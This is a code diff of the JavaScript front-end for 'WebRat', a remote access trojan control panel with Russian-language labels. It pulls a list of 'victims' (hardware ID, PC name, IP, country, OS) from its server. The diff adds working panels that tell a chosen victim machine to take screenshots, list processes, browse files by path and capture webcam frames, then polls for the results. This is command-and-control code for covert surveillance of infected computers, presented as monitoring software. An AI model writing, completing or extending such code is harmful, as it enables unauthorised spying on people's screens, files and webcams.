@@ -8,7 +8,6 @@ document.addEventListener('DOMContentLoaded', () => {
   let filter = 'all';
   let pollTimer = null;
 
-  // --- Переключение вкладок ---
   document.querySelectorAll('#menuMain .lefe-item-wrapper, .bottom-account-wrapper').forEach(item => {
     item.addEventListener('click', () => {
       const tab = item.dataset.tab;
@@ -18,16 +17,13 @@ document.addEventListener('DOMContentLoaded', () => {
     });
   });
 
-  // --- Клик по действию в меню клиента ---
   menuClient.querySelectorAll('.lefe-item-wrapper').forEach(item => {
     item.addEventListener('click', () => {
       const action = item.dataset.clientAction;
-      if (action === 'back') {
-        backToMain();
-      } else {
-        // Пока заглушка для разделов клиента
-        renderClientSection(action);
-      }
+      menuClient.querySelectorAll('.lefe-item-wrapper').forEach(x => x.classList.remove('active'));
+      item.classList.add('active');
+      if (action === 'back') backToMain();
+      else renderClientSection(action);
     });
   });
 
@@ -40,14 +36,9 @@ document.addEventListener('DOMContentLoaded', () => {
     currentTab = tab;
     currentClientHwid = null;
     stopPolling();
-    if (tab === 'webrat') {
-      renderWebRatPage();
-    } else if (tab === 'userlist') {
-      renderUserList();
-      startPolling();
-    } else {
-      renderPlaceholder(tab);
-    }
+    if (tab === 'webrat') renderWebRatPage();
+    else if (tab === 'userlist') { renderUserList(); startPolling(); }
+    else renderPlaceholder(tab);
   }
 
   function startPolling() {
@@ -57,26 +48,23 @@ document.addEventListener('DOMContentLoaded', () => {
   }
   function stopPolling() { if (pollTimer) { clearInterval(pollTimer); pollTimer = null; } }
 
-  // --- WebRat страница (о проекте) ---
   function renderWebRatPage() {
     container.innerHTML = `
       <div class="page-placeholder">
         <h1>WebRat</h1>
         <div class="author">Сделал: <b>dodo_paca</b></div>
         <div style="max-width:600px;text-align:center;margin-top:20px;line-height:1.6;color:#bbb;">
-          WebRat — это панель управления для удалённого мониторинга и администрирования.
+          WebRat — панель управления для удалённого мониторинга и администрирования.
           Выберите раздел «User list» слева, чтобы увидеть подключённых клиентов.
         </div>
       </div>
     `;
   }
 
-  // --- Заглушка ---
   function renderPlaceholder(name) {
     container.innerHTML = `<div class="page-placeholder"><h1>${name}</h1><div>В разработке…</div></div>`;
   }
 
-  // --- User list ---
   function renderUserList() {
     container.innerHTML = `
       <div class="filter-bar" id="filterBar">
@@ -103,7 +91,7 @@ document.addEventListener('DOMContentLoaded', () => {
     try {
       const r = await fetch('/api/victims');
       data = await r.json();
-    } catch (e) { console.error('fetch victims error', e); }
+    } catch (e) { console.error(e); }
 
     const filtered = data.filter(v => {
       if (filter === 'all') return true;
@@ -118,18 +106,19 @@ document.addEventListener('DOMContentLoaded', () => {
       const flag = v.countryCode
         ? `<img class="flag" src="https://flagcdn.com/24x18/${v.countryCode}.png" alt="">`
         : '';
+      const hwid = v.hwid || v.uid || 'N/A';
       return `
-        <tr class="user-row" data-hwid="${v.hwid}">
+        <tr class="user-row" data-hwid="${hwid}">
           <td><span class="pc-status ${statusClass}">
             <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
               <rect x="2" y="3" width="20" height="14" rx="2"/>
               <path d="M8 21h8M12 17v4"/>
             </svg>
           </span></td>
-          <td>${v.hwid}</td>
+          <td>${hwid}</td>
           <td>${v.pcName}</td>
           <td>${v.ip}</td>
-          <td>${flag}${v.country}</td>
+          <td>${flag}${v.country || 'N/A'}</td>
           <td>${v.os}</td>
           <td>Just now</td>
         </tr>
@@ -150,27 +139,19 @@ document.addEventListener('DOMContentLoaded', () => {
       </table>
     `;
 
-    // Клик по строке -> переходим в меню клиента
     tableWrap.querySelectorAll('.user-row').forEach(tr => {
-      tr.addEventListener('click', () => {
-        const hwid = tr.dataset.hwid;
-        openClientMenu(hwid);
-      });
+      tr.addEventListener('click', () => openClientMenu(tr.dataset.hwid));
     });
   }
 
-  // --- Меню клиента ---
   function openClientMenu(hwid) {
     currentClientHwid = hwid;
     menuMain.style.display = 'none';
     menuClient.style.display = 'flex';
     menuClient.style.flexDirection = 'column';
     menuClient.style.gap = '5px';
-
-    // подсветим кнопку Back
     menuClient.querySelectorAll('.lefe-item-wrapper').forEach(x => x.classList.remove('active'));
     menuClient.querySelector('[data-client-action="back"]').classList.add('active');
-
     container.innerHTML = `<div class="page-placeholder"><h1>${hwid}</h1><div>Выберите действие слева</div></div>`;
   }
 
@@ -183,6 +164,7 @@ document.addEventListener('DOMContentLoaded', () => {
     switchTab('userlist');
   }
 
+  // --- Разделы клиента ---
   function renderClientSection(action) {
     const names = {
       remote: 'Remote desktop',
@@ -190,15 +172,90 @@ document.addEventListener('DOMContentLoaded', () => {
       files: 'File manager',
       webcam: 'Webcam'
     };
-    container.innerHTML = `
-      <div class="page-placeholder">
-        <h1>${names[action] || action}</h1>
-        <div>Клиент: ${currentClientHwid}</div>
-        <div style="color:#666;margin-top:10px;">В разработке…</div>
-      </div>
-    `;
+    const title = names[action] || action;
+    if (action === 'remote') {
+      container.innerHTML = `
+        <div class="command-panel">
+          <h2>${title}</h2>
+          <div>Клиент: ${currentClientHwid}</div>
+          <button id="takeShotBtn">Сделать скриншот</button>
+          <div class="result-box" id="shotResult">Нажмите кнопку, чтобы запросить скриншот…</div>
+        </div>
+      `;
+      document.getElementById('takeShotBtn').addEventListener('click', () => sendCommand(action, ''));
+      pollResult(action);
+    } else if (action === 'processes') {
+      container.innerHTML = `
+        <div class="command-panel">
+          <h2>${title}</h2>
+          <div>Клиент: ${currentClientHwid}</div>
+          <button id="refreshProc">Обновить список процессов</button>
+          <div class="result-box" id="procResult">Ожидание…</div>
+        </div>
+      `;
+      document.getElementById('refreshProc').addEventListener('click', () => sendCommand(action, ''));
+      pollResult(action);
+    } else if (action === 'files') {
+      container.innerHTML = `
+        <div class="command-panel">
+          <h2>${title}</h2>
+          <div>Клиент: ${currentClientHwid}</div>
+          <input id="pathInput" placeholder="C:\\Users\\..." style="width:100%;padding:8px;background:#111;color:#eee;border:1px solid #333;border-radius:4px;">
+          <button id="listFilesBtn" style="margin-top:10px;">Показать файлы</button>
+          <div class="result-box" id="fileResult">Укажите путь и нажмите кнопку</div>
+        </div>
+      `;
+      document.getElementById('listFilesBtn').addEventListener('click', () => {
+        const p = document.getElementById('pathInput').value;
+        sendCommand(action, p);
+      });
+      pollResult(action);
+    } else if (action === 'webcam') {
+      container.innerHTML = `
+        <div class="command-panel">
+          <h2>${title}</h2>
+          <div>Клиент: ${currentClientHwid}</div>
+          <button id="webcamBtn">Получить кадр</button>
+          <div class="result-box" id="webcamResult">В разработке…</div>
+        </div>
+      `;
+      document.getElementById('webcamBtn').addEventListener('click', () => sendCommand(action, ''));
+      pollResult(action);
+    }
   }
 
-  // --- Старт ---
+  async function sendCommand(cmd, payload) {
+    if (!currentClientHwid) return;
+    await fetch('/api/command', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ hwid: currentClientHwid, cmd, payload })
+    });
+  }
+
+  async function pollResult(cmd) {
+    if (!currentClientHwid) return;
+    const r = await fetch(`/api/command/${encodeURIComponent(currentClientHwid)}/${cmd}`);
+    const list = await r.json();
+    if (list.length === 0) return;
+    const last = list[list.length - 1];
+    const res = document.getElementById(
+      cmd === 'remote' ? 'shotResult' :
+      cmd === 'processes' ? 'procResult' :
+      cmd === 'files' ? 'fileResult' :
+      'webcamResult'
+    );
+    if (res) {
+      if (cmd === 'remote') {
+        res.innerHTML = `<img src="data:image/bmp;base64,${last.result}" style="max-width:100%;border-radius:4px;">`;
+      } else if (cmd === 'files') {
+        res.textContent = last.result;
+      } else {
+        res.textContent = last.result;
+      }
+    }
+    setTimeout(() => pollResult(cmd), 5000);
+  }
+
   switchTab('webrat');
 });
